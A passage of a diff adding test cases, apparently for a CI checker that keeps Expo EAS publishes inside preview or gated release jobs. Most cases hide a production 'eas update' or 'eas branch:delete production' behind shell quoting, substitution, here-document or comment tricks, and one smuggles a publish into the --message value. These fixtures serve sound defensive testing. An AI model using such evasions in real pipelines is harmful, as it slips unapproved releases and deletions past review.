+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        'eas update --branch',
+        'node scripts/publish.mjs --branch',
+      );
+    },
+  },
+  {
+    name: 'OTA publish moved into a script',
+    rule: 'release namespace',
+    message: /every release-ota\.yml publish should run inside release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        OTA_WORKFLOW,
+        'eas update --channel',
+        'node scripts/publish.mjs --channel',
+      );
+    },
+  },
+  {
+    name: 'OTA publish moved into a script behind a comment',
+    rule: 'release namespace',
+    message: /every release-ota\.yml publish should run inside release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        OTA_WORKFLOW,
+        '          eas update --channel',
+        '          # eas update moved into the script\n          node scripts/publish.mjs --channel',
+      );
+    },
+  },
+  {
+    name: 'OTA publish moved into a script behind a trailing comment',
+    rule: 'release namespace',
+    message: /every release-ota\.yml publish should run inside release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        OTA_WORKFLOW,
+        '          eas update --channel',
+        '          : # eas update moved into the script\n          node scripts/publish.mjs --channel',
+      );
+    },
+  },
+  {
+    name: 'cleanup delete moved into a script',
+    rule: 'release namespace',
+    message: /branch-cleanup\.yml should delete the preview update branch/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        CLEANUP_WORKFLOW,
+        'eas branch:delete "$BRANCH"',
+        'node scripts/delete.mjs "$BRANCH"',
+      );
+    },
+  },
+  {
+    name: 'preview namespace only in an inline comment',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(workflows, PREVIEW_WORKFLOW, '--branch "preview/$BRANCH" ', '');
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '--environment preview --non-interactive',
+        '--environment preview --non-interactive # --branch "preview/$BRANCH"',
+      );
+    },
+  },
+  {
+    name: 'a second preview publish without the namespace',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '--environment preview --non-interactive',
+        '--environment preview --non-interactive\n          eas update --message again --non-interactive',
+      );
+    },
+  },
+  {
+    name: 'a preview publish chained to another command',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '--environment preview --non-interactive',
+        '--environment preview --non-interactive || true',
+      );
+    },
+  },
+  {
+    name: 'a preview publish with a branch inside its message',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '--branch "preview/$BRANCH" --message "${MESSAGE:-$GITHUB_SHA}"',
+        '--message "x --branch "preview/$BRANCH" y"',
+      );
+    },
+  },
+  {
+    name: 'a preview publish with an unknown flag',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '--environment preview --non-interactive',
+        '--environment preview --non-interactive --chan production',
+      );
+    },
+  },
+  {
+    name: 'preview branch env already namespaced',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        'BRANCH: ${{ github.ref_name }}',
+        'BRANCH: preview/${{ github.ref_name }}',
+      );
+    },
+  },
+  {
+    name: 'a channel publish split across a continuation',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: |\n          eas \\\n            update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a channel publish through EAS_BIN',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: \'"$EAS_BIN" update --channel production --non-interactive\'\n',
+      );
+    },
+  },
+  {
+    name: 'a channel publish with a quoted command name',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        "    runs-on: ubuntu-latest\n    steps:\n      - run: e'a's update --channel production --non-interactive\n",
+      );
+    },
+  },
+  {
+    name: 'cleanup reassigning the branch first',
+    rule: 'release namespace',
+    message: /deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        CLEANUP_WORKFLOW,
+        'run: eas branch:delete "$BRANCH" --non-interactive',
+        'run: |\n          BRANCH=production\n          eas branch:delete "$BRANCH" --non-interactive',
+      );
+    },
+  },
+  {
+    name: 'a delete split across a continuation',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: |\n          eas \\\n            branch:delete production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'preview message left open to word splitting',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '--message "${MESSAGE:-$GITHUB_SHA}"',
+        '--message ${MESSAGE:-$GITHUB_SHA}',
+      );
+    },
+  },
+  {
+    name: 'preview message expanding to several words',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(workflows, PREVIEW_WORKFLOW, '"${MESSAGE:-$GITHUB_SHA}"', '"${ARGS[@]}"');
+    },
+  },
+  {
+    name: 'preview publish through an unquoted EAS_BIN',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        'eas update --branch',
+        '$EAS_BIN update --branch',
+      );
+    },
+  },
+  {
+    name: 'a channel publish behind an attached redirection',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas update>/dev/null --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a channel publish with a redirection before its subcommand',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas 2>/dev/null update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a channel publish piped without a space',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas update|tee update.log\n',
+      );
+    },
+  },
+  {
+    name: 'cleanup deleting production behind an attached redirection',
+    rule: 'release namespace',
+    message:
+      /branch-cleanup\.yml job delete-update-branch deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        CLEANUP_WORKFLOW,
+        'eas branch:delete "$BRANCH"',
+        'eas branch:delete>/dev/null production',
+      );
+    },
+  },
+  {
+    name: 'cleanup through an unquoted EAS_BIN',
+    rule: 'release namespace',
+    message:
+      /branch-cleanup\.yml job delete-update-branch deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        CLEANUP_WORKFLOW,
+        'eas branch:delete "$BRANCH"',
+        '$EAS_BIN branch:delete "$BRANCH"',
+      );
+    },
+  },
+  {
+    name: 'a delete piped without a space',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas branch:delete|tee delete.log\n',
+      );
+    },
+  },
+  {
+    name: 'a quoted redirection sign before the command name',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: FOO=">" eas update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a here-string with a space before the subcommand',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas <<<"a b" update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a named descriptor redirection before the subcommand',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas {fd}>/dev/null update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a here-document marker before the subcommand',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas <<- EOF update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a process substitution before the subcommand',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas < <(true) update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a versioned package name before the subcommand',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: npx eas-cli@latest update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a delete behind a here-string with a space',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas <<<"a b" branch:delete production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a self-repository action reference',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client runs \$\/\.github\/actions\/setup-node, whose commands the release namespace check cannot read/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - uses: $/.github/actions/setup-node\n',
+      );
+    },
+  },
+  {
+    name: 'a container action runs its own commands',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client runs docker:\/\/node:22, whose commands the release namespace check cannot read/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - uses: docker://node:22\n',
+      );
+    },
+  },
+  {
+    name: 'a local action publishes from an ungated job',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a local action deletes a release branch',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows, actions) {
+      actions.set('drop-branch', {
+        runs: {
+          using: 'composite',
+          steps: [{ run: 'eas branch:delete production --non-interactive', shell: 'bash' }],
+        },
+      });
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - uses: ./.github/actions/drop-branch\n',
+      );
+    },
+  },
+  {
+    name: 'a local action that calls itself still has its publish judged',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows, actions) {
+      actions
+        .get('setup-node')
+        .runs.steps.push(
+          { uses: './.github/actions/setup-node' },
+          { run: 'eas update --channel production --non-interactive', shell: 'bash' },
+        );
+    },
+  },
+  {
+    name: 'a comment that ends in a backslash hides the next command',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ continues a line that may end in a comment, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: '# note\\\neas update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an escaped backslash at a line end hides the next command',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'echo note\\\\\neas update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a publish that ends its step on a backslash',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas update --channel production --non-interactive \\',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an EAS command line leaves a quote open onto the next',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas "--message=\n" update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a here-document delimiter that ends in a backslash hides the next command',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: "cat <\\\n<'x\\'\nx\\\neas update --channel production --non-interactive",
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a quote opened and closed on other lines hides an EAS subcommand',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'FOO="\n" eas "\n" update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a command substitution carries an EAS subcommand onto the next line',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'e\\\nas $(\necho update) --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a substitution inside a quote carries an EAS subcommand onto the next line',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas "$(echo "\n")" update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a backtick substitution carries a quoted EAS command onto the next line',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'e"a"s `\necho update` --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a case pattern closes a substitution that carries an EAS subcommand',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas $(case x in x)\necho update;; esac) --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a subshell inside a substitution carries an EAS subcommand onto the next line',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas $( (:)\necho update) --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an escaped quote holds a double-quoted word open across lines',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas "\\"\n" update --channel production --non-interactive #"',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a $[ expression carries an EAS subcommand onto the next line',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas $[\n1] update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a "#" inside a word does not end an EAS command line',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas x#"\n" update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an ANSI-C quote escapes its closing quote onto the next line',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: "eas $'\\'\n' update --channel production --non-interactive #'",
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a quote inside a parameter expansion holds it open across lines',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: "eas ${X:-'}'\\'\n} update --channel production --non-interactive",
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a quote inside a quoted parameter expansion holds it open across lines',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas "${X:-"}"\n}" update --channel production --non-interactive #"',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a "#" inside a word before a process substitution carries an EAS subcommand onto the next line',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas x#<(\n:) update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a continuation splits the EAS binary variable before a substitution',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: '"$\\\n{EAS_BIN}" $(\necho update) --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an array subscript holds a closing parenthesis inside a substitution',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'declare -A a\neas $(a[ ) ]=1\n) update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a compound array assignment holds a closing parenthesis inside a substitution',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'declare -A a\neas $(a=( [ ) ]=1 )\n) update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a "#" inside an array subscript opens no comment',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: "declare -A a\na[ #'\n' ]=1; eas ${X:+'\n'} update --channel production --non-interactive # '",
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an input process substitution inside a parameter expansion holds its closing brace',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas ${X:+<(echo }\n)} update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an output process substitution inside a parameter expansion holds its closing brace',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas ${X:+>(echo }\n)} update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an input process substitution inside a quoted parameter expansion holds its closing brace',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas 2>"/dev/null${X:+<(echo }"\n" )}" update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'an output process substitution inside a quoted parameter expansion holds its closing brace',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas 2>"/dev/null${X:+>(echo }"\n" )}" update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a comment inside a substitution hides its closing parenthesis',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas $( # )\n) update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a comment after an operator hides a closing parenthesis',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas $(:;#)\n) update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a continuation splits the opening of a parameter expansion',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas $\\\n{X:+\n} update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a here-document delimiter that ends in a backslash hides a split EAS name',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: "cat <<'x\\'\nx\\\nea\\\ns update --channel production --non-interactive",
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a bash 5.3 command substitution hides a comment that closes it',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      actions.get('setup-node').runs.steps.push({
+        run: 'eas ${ # }\n} update --channel production --non-interactive',
+        shell: 'bash',
+      });
+    },
+  },
+  {
+    name: 'a job runs a local action the namespace check cannot read',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client runs \.\/scripts\/publish, whose commands the release namespace check cannot read/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - uses: ./scripts/publish\n',
+      );
+    },
+  },
+  {
+    name: 'a local JavaScript action hides its commands',
+    rule: 'release namespace',
+    message:
+      /ci\.yml job [\w-]+ runs \.\/\.github\/actions\/setup-node, whose commands the release namespace check cannot read/u,
+    mutate(workflows, actions) {
+      Object.assign(actions.get('setup-node').runs, { using: 'node24', main: 'index.js' });
+    },
+  },
+  {
+    name: 'an Expo sub-action publishes the preview',
+    rule: 'release namespace',
+    message:
+      /preview-update\.yml job publish-preview runs expo\/expo-github-action\/preview@5273c2136bd09c2a341fe3340d3e767ce5a13015, whose commands the release namespace check cannot read/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '        run: eas update:configure --platform android --non-interactive\n',
+        '        run: eas update:configure --platform android --non-interactive\n      - uses: expo/expo-github-action/preview@5273c2136bd09c2a341fe3340d3e767ce5a13015\n',
+      );
+    },
+  },
+  {
+    name: 'an Expo sub-action whose path holds an @',
+    rule: 'release namespace',
+    message:
+      /preview-update\.yml job publish-preview runs expo\/expo-github-action\/@preview@5273c2136bd09c2a341fe3340d3e767ce5a13015, whose commands the release namespace check cannot read/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '        run: eas update:configure --platform android --non-interactive\n',
+        '        run: eas update:configure --platform android --non-interactive\n      - uses: expo/expo-github-action/@preview@5273c2136bd09c2a341fe3340d3e767ce5a13015\n',
+      );
+    },
+  },
+  {
+    name: 'a preview publish with a command in its message',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '"${MESSAGE:-$GITHUB_SHA}"',
+        '"$(eas update --channel production)"',
+      );
+    },
+  },
+  {
+    name: 'a preview publish naming a second branch',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '--branch "preview/$BRANCH"',
+        '--branch production --branch "preview/$BRANCH"',
+      );
+    },
+  },
+  {
+    name: 'a preview publish whose message is a flag',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '"${MESSAGE:-$GITHUB_SHA}"',
+        '--channel=production',
+      );
+    },
+  },
+  {
+    name: 'a preview publish behind a quoted command name',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
